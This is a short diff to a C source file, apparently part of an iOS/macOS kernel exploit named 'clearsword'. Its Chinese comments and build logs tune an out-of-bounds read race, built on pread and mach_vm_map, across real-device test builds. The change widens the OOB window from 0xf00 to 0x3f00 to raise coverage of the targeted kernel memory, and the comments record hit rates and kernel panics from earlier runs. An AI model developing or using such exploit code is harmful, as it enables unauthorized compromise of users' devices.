@@ -828,8 +828,9 @@ int clearsword_run(void) {
     ds_log_open_file();
 
     /* 版本标记：一眼确认装的是哪个包 */
-    LOG_K("################ BUILD 55 ################");
-    LOG_K("# build: 55  map-budget=200000/round  gate=per-round  free_thread=resident");
+    LOG_K("################ BUILD 56 ################");
+    LOG_K("# build: 56  oob_size=0x3f00  map-budget=200000/round  gate=per-round");
+    LOG_K("# fix11: oob_size 0xf00->0x3f00（窗口覆盖率 23%->98%；11 次实测实际只读到 1.6~3.7% 内存）");
     LOG_K("# fix10: 单轮 map 预算 100000->200000（BUILD54 三次 10 万次=300页/7.3%覆盖，0/3 命中）");
     LOG_K("# fix9: 单轮 map 预算 20000->100000（BUILD53 五次实测 0.06% 换页率，20000 只覆盖 46~219KB）");
     LOG_K("# fix8: 单轮 mach_vm_map 预算（BUILD52 五次真机 5/5 都在 OOB 阶段 panic）");
@@ -862,7 +863,20 @@ int clearsword_run(void) {
     // 2 pages
     g_ctx.target_file_size = vm_page_size * 2;
     g_ctx.oob_offset = 0x100;
-    g_ctx.oob_size = 0xf00;
+    /*
+     * BUILD 56：0xf00 -> 0x3f00（窗口覆盖率 23% -> 98%）。
+     *
+     * 11 次真机（BUILD53/54/55）全不命中，而覆盖率账算下来是：
+     *   页覆盖率 7~16% × 窗口覆盖率 23% = 实际只读到 1.6~3.7% 的 search_mapping。
+     * 也就是说即使扫完 4096 页，也有 77% 的内存从来没被读过。
+     *
+     * 边界核对（target_file_size = 0x8000）：
+     *   iov_len = oob_offset + oob_size = 0x100 + 0x3f00 = 0x4000
+     *   iov_base = pc_address + 0x3f00 -> 覆盖 [0x3f00, 0x7f00) < 0x8000 ✓
+     *   pread 从 0x4000 读 0x3f00 -> 文件 [0x4000, 0x7f00) < 0x8000 ✓
+     * 竞态仍只落在 pc_address 的第二个 16KB 页内，不增加参与的页数。
+     */
+    g_ctx.oob_size = 0x3f00;
     g_ctx.n_of_oob_pages = 2;
 
     arc4random_buf(&g_ctx.random_marker, sizeof(g_ctx.random_marker));
